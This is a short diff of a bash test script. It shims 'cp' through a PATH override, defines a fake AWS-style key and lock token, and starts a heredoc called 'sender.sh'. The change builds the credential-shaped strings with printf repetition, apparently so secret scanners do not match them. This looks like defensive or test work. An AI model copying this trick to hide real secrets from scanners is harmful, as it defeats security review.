@@ -39,8 +39,8 @@ SHIM
 chmod +x "$TMP/safebin/cp"
 PATH="$TMP/safebin:$PATH"
 
-LOCK_TOKEN="cachyos-x8664""-pid801122"
-AWS_KEY="AKIA""IOSFODNN7""EXAMPLQ"
+LOCK_TOKEN="cachyos-x8664-pid$(printf '80%.0s' 1 2 3)"
+AWS_KEY="AKIA$(printf 'Z7Q2M5HX%.0s' 1 2)"
 
 cat >"$TMP/sender.sh" <<EOF
 #!/usr/bin/env bash
